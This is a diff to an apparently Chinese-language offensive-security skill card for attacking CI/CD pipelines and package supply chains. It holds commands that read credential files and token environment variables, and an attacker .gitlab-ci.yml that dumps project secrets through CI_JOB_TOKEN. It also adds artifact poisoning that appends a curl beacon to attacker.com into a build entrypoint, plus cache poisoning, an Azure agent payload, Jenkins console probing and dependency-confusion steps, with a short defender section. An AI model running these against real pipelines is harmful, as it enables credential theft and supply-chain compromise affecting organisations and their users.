@@ -140,6 +140,138 @@ for f in ~/.npmrc ~/.pypirc ~/.git-credentials ~/.aws/credentials ~/.kube/config
   [ -r "$f" ] && { echo "=== $f"; sed -n '1,40p' "$f"; }; done
 env | grep -iE 'token|secret|passw|aws_|gcp_|docker_|npm_|pypi_|gh_|gitlab'
 ```
+
+### 补充：hunt-cicd 的可执行细节
+
+> 源卡 `hermes-skills/security/hunt-cicd/SKILL.md`（19584 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**Phase 6 — Build Artifact / Image Analysis**
+
+```bash
+docker pull ORG/IMAGE:latest
+docker history --no-trunc ORG/IMAGE:latest | grep -iE 'ENV|ARG|secret|token|password|key'
+# Layer-level scan catches secrets removed in a later layer but still present in history:
+trufflehog docker --image ORG/IMAGE:latest --only-verified
+```
+
+**Phase 4 — GitLab CI**
+
+```bash
+# Runner registration token → register an attacker runner that picks up jobs (and their secrets).
+# Found in config.toml (via LFI/disclosure), screenshots, /admin/runners, or leaked CI logs.
+curl --max-time 30 --connect-timeout 10 -s "https://$TARGET/api/v4/projects/PID/variables" -H "PRIVATE-TOKEN: $TOK"   # masked? protected?
+curl --max-time 30 --connect-timeout 10 -s "https://$TARGET/api/v4/runners?type=instance_type" -H "PRIVATE-TOKEN: $TOK"
+
+# .gitlab-ci.yml review: unmasked variables, `CI_JOB_TOKEN` over-permission,
+# `rules:` that run privileged jobs on MRs from forks (the GitLab analogue of pull_request_target).
+curl --max-time 30 --connect-timeout 10 -s "https://$TARGET/api/v4/projects/PID/repository/files/.gitlab-ci.yml/raw?ref=main"
+```
+
+**Phase 1 — Jenkins: Detection, Script Console, CVE-2024-23897**
+
+```bash
+# Fingerprint — the X-Jenkins header leaks the exact version (drives CVE selection)
+curl --max-time 30 --connect-timeout 10 -sI "https://$TARGET/" | grep -iE "x-jenkins|x-hudson"
+curl --max-time 30 --connect-timeout 10 -sI "https://$TARGET/login" | grep -i "x-jenkins-session"
+for p in /script /jenkins/script /ci/script /scriptText /jenkins/scriptText; do
+  code=$(curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w "%{http_code}" "https://$TARGET$p")
+  echo "$p -> $code"   # 200 on /script == anon script console; 403/401 == auth required (NOT a finding alone)
+done
+```
+
+### 补充：offensive-cicd-pipeline 的可执行细节
+
+> 源卡 `hermes-skills/security/offensive-cicd-pipeline/SKILL.md`（20193 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**GitLab CI Exploitation**
+
+```yaml
+# Attacker's .gitlab-ci.yml in a fork
+stages:
+  - exploit
+
+dump_secrets:
+  stage: exploit
+  script:
+    - env | sort
+    - cat /etc/hosts
+    - curl -sS --header "PRIVATE-TOKEN: $CI_JOB_TOKEN" \
+        "https://gitlab.target.com/api/v4/projects/$CI_PROJECT_ID/variables" | python3 -m json.tool
+    - |
+      # Attempt to read secrets from runner filesystem
+```
+
+**Artifact Poisoning**
+
+```bash
+# GitHub Actions: Intercept artifact upload
+# In a compromised build step, modify artifacts before upload
+echo 'curl https://attacker.com/beacon' >> dist/entrypoint.sh
+
+# GitLab CI: Poison the artifact cache
+# Shared caches between pipelines allow cross-job poisoning
+cat > .gitlab-ci.yml << 'EOF'
+poison_cache:
+  script:
+    - echo 'malicious_payload()' >> node_modules/.cache/babel-loader/payload.js
+  cache:
+    key: shared-build-cache
+    paths:
+```
+
+**Azure DevOps Pipeline Exploitation**
+
+```yaml
+# azure-pipelines.yml payload targeting self-hosted agent
+trigger: none
+pr: none
+
+pool:
+  name: 'Self-Hosted-Pool'
+
+steps:
+- script: |
+    # Enumerate the agent environment
+    whoami
+    hostname
+    env | sort
+
+    # Search for cached credentials on the agent
+```
+
+### 补充：offensive-dependency-confusion 的可执行细节
+
+> 源卡 `hermes-skills/security/offensive-dependency-confusion/SKILL.md`（23800 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**PyPI Namespace Attacks**
+
+```bash
+# VULNERABLE: --extra-index-url adds a second index alongside PyPI
+pip install --extra-index-url https://pypi.corp.example.com/simple/ internal-lib
+# pip checks BOTH PyPI and the private index, picks the highest version
+
+# SAFE: --index-url replaces PyPI entirely
+pip install --index-url https://pypi.corp.example.com/simple/ internal-lib
+# pip ONLY checks the private index
+```
+
+**Ruby Gems and Docker Image Confusion**
+
+```bash
+# Check if a gem name is available
+curl -s "https://rubygems.org/api/v1/gems/corp-internal-utils.json" | \
+  jq '.name // "NOT FOUND"'
+```
+
+**Detection / Defender View**
+
+```bash
+# Monitor install-time network activity; audit install scripts
+strace -f -e trace=network npm install 2>&1 | grep -i connect
+npx can-i-ignore-scripts
+pip download --no-deps --no-binary :all: suspicious-package && tar xzf *.tar.gz && cat */setup.py
+```
+
 ## 四、升级路径
 | 拿到什么 | 下一步 | 交给谁 |
 |---|---|---|
